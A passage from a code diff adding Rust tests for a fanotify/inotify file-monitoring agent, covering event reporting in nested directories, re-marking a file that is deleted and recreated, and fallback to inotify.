+        let deep = sub.join("deep").join("evil");
+        std::fs::write(&shallow, b"x").unwrap();
+        std::fs::write(&deep, b"x").unwrap();
+        let seen = paths_within(&mut rx, 300);
+        for p in [&shallow, &deep] {
+            assert!(
+                seen.iter().any(|s| s == p.to_str().unwrap()),
+                "{p:?} 未上报：{seen:?}"
+            );
+        }
+
+        drop(worker);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// 单文件目标删后原地重建（可能复用同一 inode 号）：周期补扫重打 mark，之后的修改照常上报。需要 root
+    #[test]
+    fn fanotify_remarks_file_recreated_in_place() {
+        let dir = temp_root("fa-recreate-file");
+        let rc = dir.join("bashrc");
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(&rc, b"a").unwrap();
+        let Ok((st, _)) = fa_setup(&[rc.to_string_lossy().into_owned()]) else {
+            let _ = std::fs::remove_dir_all(&dir);
+            return;
+        };
+        let (sink, mut rx) = test_sink();
+        let worker = Worker::spawn(move |stop| fa_run(st, "agent-t", &sink, stop));
+
+        std::fs::remove_file(&rc).unwrap();
+        std::fs::write(&rc, b"b").unwrap();
+        // 等补扫：poll 超时 1 秒后必然跑一轮
+        paths_within(&mut rx, 1500);
+
+        std::fs::write(&rc, b"c").unwrap();
+        let seen = paths_within(&mut rx, 300);
+        assert!(seen.iter().any(|s| s == rc.to_str().unwrap()), "{seen:?}");
+
+        drop(worker);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn silent_fanotify_rebuilds_fall_back_to_inotify() {
+        // 第 1 次静默重建仍允许再试一次 fanotify（容忍瞬时故障）
+        assert!(should_prefer_fanotify_on_rebuild(Backend::Fanotify, 0));
+        // 连续第 2 次仍静默（如 LXC 容器内 fanotify 建得起来但收不到事件），必须回落 inotify
+        assert!(!should_prefer_fanotify_on_rebuild(Backend::Fanotify, 1));
+        assert!(!should_prefer_fanotify_on_rebuild(Backend::Fanotify, 4));
+        // 已切到 inotify 后保持 inotify，不再来回震荡
+        assert!(!should_prefer_fanotify_on_rebuild(Backend::Inotify, 0));
     }
 }
